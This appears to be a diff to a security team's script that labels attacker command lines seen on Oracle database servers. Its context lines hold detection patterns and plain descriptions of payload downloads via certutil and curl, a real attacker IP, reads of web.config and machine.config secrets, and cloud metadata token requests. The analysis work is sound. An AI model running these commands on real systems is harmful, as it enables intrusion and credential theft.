@@ -91,7 +91,7 @@ COMMAND_NOTES = [
     (r"87\.118\.88\.159", "Loader: downloads Chrome-1.exe from 87.118.88.159 with certutil (its name broken up with quotes to hide it), saves it in C:\\Windows\\Temp and starts it. The arguments carry a Linux shell script that fetches and runs 'lake' from the same server."),
     (r"vmware\.exe.*-outfile v\.exe", "Loader: downloads vmware.exe from a public IP address into %TEMP% as v.exe and starts it (saps is Start-Process). The URL is built at run time so it does not appear as plain text."),
     (r"^type .*machine\.config", "Prints the .NET machine.config. It can hold the machineKey, which lets an attacker forge ViewState and run code, and connection strings."),
-    (r"^type .*applicationhost\.config", "Prints the IIS configuration: every site and its folder, app-pool identities and any stored credentials."),
+    (r"^type .*applicationhost\.config", "Prints the web server configuration: every site and its folder, app-pool identities and any stored credentials."),
     (r"^type .*web\.config", "Prints a web.config file, which holds connection strings, the machineKey and API keys."),
     (r"metadata\.google\.internal", "Asks the Google Cloud metadata service for the access token of the VM's service account."),
     (r"latest/api/token", "Requests an AWS IMDSv2 session token, which is needed before the instance's role credentials can be read."),
@@ -144,11 +144,11 @@ PATTERNS = [
     ('findstr /si /i /m "<secret words>" <config files>', r"^findstr .*(password|machinekey|secret|connectionstring|api|aws_)",
      "Searches config files for passwords, keys and connection strings and lists the files that contain them."),
     ("findstr /i /c:<site, bindingInformation or physicalPath> applicationHost.config", r"^findstr .*(<site |bindinginformation|physicalpath).*applicationhost\.config",
-     "Reads the IIS site list, bindings (host names and ports) and site folders from applicationHost.config, to find every site on the server and where its files are."),
+     "Reads the site list, bindings (host names and ports) and site folders from applicationHost.config, to find every site on the server and where its files are."),
     ("curl -o C:\\Windows\\Temp\\<random>.tmp http://<IP>/p.dat", r"curl\s+-o c:\\windows\\temp\\\S+\.tmp http://\S+/p\.dat",
      "Downloads p.dat from a public IP address into C:\\Windows\\Temp under a random .tmp name."),
     ("type <path>\\(web|machine|applicationHost).config", r"^type\s.*\.config",
-     "Prints .NET and IIS config files, which hold connection strings, the machineKey and credentials."),
+     "Prints .NET config files, which hold connection strings, the machineKey and credentials."),
     ("whoami & hostname & ver & ipconfig | findstr IPv4 & for /f ... ('dir /s /b C:\\inetpub\\wwwroot\\web.config') do @type", r"dir /s /b .*web\.config",
      "Recon, then finds every web.config under the web root and prints it."),
     ("powershell -NoProfile -NonInteractive -EncodedCommand <Get-ChildItem Env: ...>", r"get-childitem env:",
@@ -322,7 +322,7 @@ def command_table(commands, scope):
              "on their own (whoami, ipconfig and similar) are left out. Depths under oracle.exe: 1 is a direct child of "
              "the Oracle database process, 2 a grandchild, and so on; the number in brackets is how many servers ran the command at "
              "that depth. A shell command and the process it starts show two depths. Depth 0 is a process CryptoGuard caught "
-             "encrypting files that was not started under IIS.", "",
+             "encrypting files that was not started under oracle.exe.", "",
              "| # | Endpoints | Customers | Depths under oracle.exe | Command line | What it does |", "|---|---|---|---|---|---|"]
     top = sorted(commands.items(), key=lambda kv: (-len(kv[1]["endpoints"]), -len(kv[1]["customers"]), kv[0]))
     for i, (key, c) in enumerate(top[:TOP_COMMANDS], 1):
@@ -919,7 +919,7 @@ def report(ranked, manifest, all_hosts, lsp_count, overview, rows, access, unblo
               "antivirus killers by name; generic malware only in the Oracle database process, a process it started or a program in "
               "a staging folder, counted as a download because Sophos blocked it rather than as a run; CryptoGuard catching encryption; and AmsiGuard blocking code inside the Oracle database process. "
               "They are not command lines, so the command-line tables leave them out, except CryptoGuard's, which "
-              "keeps the encrypting process's command line (depth 0: not started under IIS).",
+              "keeps the encrypting process's command line (depth 0: not started under oracle.exe).",
               f"- A command run more than {A.PERIODIC} times on one server is treated as routine and ignored. A single "
               "recon command, or dr_persist_22a below case-creating severity, does not set a tier on its own.",
               f"- Command lines reviewed by hand and found to be the customer's own software ({len(C.BENIGN)} kinds, "
